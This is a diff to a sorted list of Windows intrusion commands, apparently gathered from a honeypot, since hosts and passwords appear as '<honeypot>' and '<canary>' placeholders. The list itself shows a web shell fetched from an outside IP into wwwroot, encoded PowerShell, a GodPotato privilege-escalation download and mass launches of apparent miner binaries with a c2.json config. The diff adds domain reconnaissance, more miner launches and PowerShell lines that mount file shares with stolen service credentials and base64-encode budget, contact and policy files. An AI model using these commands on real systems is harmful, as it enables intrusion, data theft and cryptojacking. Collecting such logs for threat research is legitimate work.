@@ -1180,6 +1180,7 @@ net group "Domain Controllers" /domain
 net use * /delete /y
 net user svcsqlagent /domain
 netsh winhttp show proxy
+nltest /dsgetdc:<honeypot>
 powershell -NoP -Command "iwr http://203.194.113.6:18099/s.aspx -OutFile C:\inetpub\wwwroot\s.aspx"
 powershell -NoProfile -EncodedCommand JAB0AD0ARwBlAHQALQBDAG8AbgB0AGUAbgB0ACAAJwBDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAHIAZQBjAHYAXwBhAGwAaQB2AGUALgB0AHgAdAAnACAALQBSAGEAdwAgAC0ARQByAHIAbwByAEEAYwB0AGkAbwBuACAAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAFIARQBDAFYAPQBbACcAIAArACAAWwBzAHQAcgBpAG4AZwBdACQAdAAgACsAIAAnAF0AJwApAAoA
 powershell -NoProfile -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAGIAPQBbAEkATwAuAEYAaQBsAGUAXQA6ADoAUgBlAGEAZABBAGwAbABCAHkAdABlAHMAKAAnAEMAOgBcAFUAcwBlAHIAcwBcAFAAdQBiAGwAaQBjAF
@@ -1425,7 +1426,6 @@ net config workstation
 net use \\<honeypot>\IPC$ /user:<honeypot>\svcsqlagent <canary>
 net use \\DEN-DC-01\IPC$ /user:<honeypot>\svciis "<canary>"
 net user svcbackup /domain
-nltest /dsgetdc:<honeypot>
 ping -n 1 -w 2000 nginx-forwarding-production.up.railway.app
 powershell -NoP -Command "Add-Content -Path 'C:\Windows\Temp\psl.b64' -Value '<base64 blob>' -NoNewline -Encoding
 powershell -NoP -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAQwBvAG4AdABpAG4AdQBlACcACgAkAG8APQBAACgAKQAKAHQAcgB5ACAAewAKACQAZABlACAAPQAgAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAEQAaQByAGUAYwB0AG8AcgB5
@@ -8214,6 +8214,7 @@ taskkill /F /PID 7076 >nul 2>&1
 taskkill /F /PID 7248 >nul 2>&1
 taskkill /F /PID 7460 >nul 2>&1
 taskkill /F /PID 7476 >nul 2>&1
+taskkill /F /PID 7812 >nul 2>&1
 taskkill /F /PID 8072 >nul 2>&1
 taskkill /F /PID 8176 >nul 2>&1
 taskkill /F /PID 9404 >nul 2>&1
@@ -8466,6 +8467,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w42fae.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w430ad.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w435be.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w43e0c.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w461fe.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w46eb1.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w47dd1.cmd"
@@ -8475,6 +8477,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4b215.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4b2da.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4befb.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4dd93.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4eb9e.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4f0f9.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w4f808.cmd"
@@ -8507,6 +8510,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w6f65d.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w6f711.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w709f2.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w71cfe.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w728cb.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w734a5.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w75102.cmd"
@@ -8633,6 +8637,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we31a5.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\we4c78.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wed81f.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wed942.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wef03f.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wf1559.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\wf351f.cmd"
@@ -9245,6 +9250,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w42954.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w42fae.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w430ad.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w435be.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w43e0c.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w461fe.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w46eb1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w47dd1.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9255,6 +9261,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w4b215.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4b2da.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4befb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4c4a4.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w4dd93.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4dfe7.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4eb9e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w4f0f9.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9311,6 +9318,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w6f65d.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w6f711.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w709f2.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w70f40.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w71cfe.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w728cb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w734a5.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w73744.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -9485,6 +9493,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\we772e.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\we7f3f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wea2cb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wed031.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\wed942.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wee0ea.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wef03f.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\wefd7e.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -11850,6 +11859,7 @@ nltest /dclist:<honeypot>
 nltest /dclist:<honeypot> > C:\Windows\Temp\o_rgcts3.txt 2>&1
 nltest /domain_trusts > C:\Windows\Temp\o_oznry5.txt 2>&1
 nltest /dsgetdc:<honeypot> > C:\Windows\Temp\o_8sswp2.txt 2>&1
+nltest /dsgetsite
 nslookup DEN-SQL-01
 nslookup c9mexo.nyu9.com 2>&1 & echo ---- & echo END
 nslookup leathercares.com 2>&1
@@ -11945,7 +11955,20 @@ powershell -NoP -Command "$s=Get-Content 'C:\Windows\Temp\gp.b64' -Raw; Write-Ou
 powershell -NoP -Command "$s=Get-Content 'C:\Windows\Temp\ps64.b64' -Raw; [IO.File]::WriteAllBytes('C:\Windows\Temp\ps64.exe', [Convert]::FromBase64String($s)); Write-Output ('DONE ' + (Get-Item 'C:\Windows\Temp\ps64.exe').Length)"
 powershell -NoP -Command "$s=Get-Content 'C:\Windows\Temp\psl.b64' -Raw; [IO.File]::WriteAllBytes('C:\Windows\Temp\psl.exe', [Convert]::FromBase64String($s)); Write-Output 'DECODED'"
 powershell -NoP -Command "$s=Get-Content 'C:\Windows\Temp\t1.txt' -Raw; Write-Output $s.Length; Write-Output $s.Substring(0,120)"
+powershell -NoP -Command "& net use \\DEN-FS-01\Accounts /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Accounts\Accounts_Policies.docx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Accounts /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Accounts\Budget_2026.xlsx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Accounts /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Accounts\Contacts.xlsx'))"
 powershell -NoP -Command "& net use \\DEN-FS-01\Backup /user:<honeypot>\svcbackup "<canary>" | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Backup\site\bin\harb.web.dll'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Infra /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Infra\Budget_2026.xlsx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Infra /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Infra\Contacts.xlsx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Infra /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Infra\Infra_Policies.docx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Infra /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Infra\Meeting_Notes.docx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Infra /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Infra\Procedures.docx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Sales /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Sales\Budget_2026.xlsx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Sales /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Sales\Meeting_Notes.docx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\Sales /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\Sales\Org_Chart.pdf'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\ServiceDesk /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\ServiceDesk\Budget_2026.xlsx'))"
+powershell -NoP -Command "& net use \\DEN-FS-01\ServiceDesk /user:<honeypot>\svcbackup '<canary>' | Out-Null; [Convert]::ToBase64String([IO.File]::ReadAllBytes('\\DEN-FS-01\ServiceDesk\Procedures.docx'))"
 powershell -NoP -Command "(New-Object Net.WebClient).DownloadFile('http://194.165.16.21:18126/GodPotato-NET4.exe','C:\Windows\Temp\w11gp.exe')"
 powershell -NoP -Command "(New-Object Net.WebClient).DownloadFile('http://194.165.16.21:18126/GodPotato-NET4.exe','C:\Windows\Temp\w11gp2.exe'); Write-Output (Get-Item 'C:\Windows\Temp\w11gp2.exe').Length"
 powershell -NoP -Command "Get-ChildItem C:\Windows\Temp | Select-Object Name,Length | Format-Table -AutoSize | Out-String -Width 200"
@@ -12837,6 +12860,7 @@ taskkill /F /PID 10920 >nul 2>&1
 taskkill /F /PID 10948 >nul 2>&1
 taskkill /F /PID 11028 >nul 2>&1
 taskkill /F /PID 11064 >nul 2>&1
+taskkill /F /PID 11080 >nul 2>&1
 taskkill /F /PID 11092 >nul 2>&1
 taskkill /F /PID 11108 >nul 2>&1
 taskkill /F /PID 11116 >nul 2>&1
@@ -13022,7 +13046,6 @@ taskkill /F /PID 7688 >nul 2>&1
 taskkill /F /PID 7696 >nul 2>&1
 taskkill /F /PID 7716 >nul 2>&1
 taskkill /F /PID 7772 >nul 2>&1
-taskkill /F /PID 7812 >nul 2>&1
 taskkill /F /PID 7820 >nul 2>&1
 taskkill /F /PID 7860 >nul 2>&1
 taskkill /F /PID 7864 /PID 10656 >nul 2>&1
@@ -13038,6 +13061,7 @@ taskkill /F /PID 8060 >nul 2>&1
 taskkill /F /PID 8076 >nul 2>&1
 taskkill /F /PID 8148 >nul 2>&1
 taskkill /F /PID 8192 >nul 2>&1
+taskkill /F /PID 8224 >nul 2>&1
 taskkill /F /PID 8232 >nul 2>&1
 taskkill /F /PID 8268 /PID 7244 >nul 2>&1
 taskkill /F /PID 8284 >nul 2>&1
@@ -13068,6 +13092,7 @@ taskkill /F /PID 9088 >nul 2>&1
 taskkill /F /PID 9136 >nul 2>&1
 taskkill /F /PID 9160 >nul 2>&1
 taskkill /F /PID 9260 >nul 2>&1
+taskkill /F /PID 9264 >nul 2>&1
 taskkill /F /PID 9296 >nul 2>&1
 taskkill /F /PID 9308 >nul 2>&1
 taskkill /F /PID 9320 >nul 2>&1
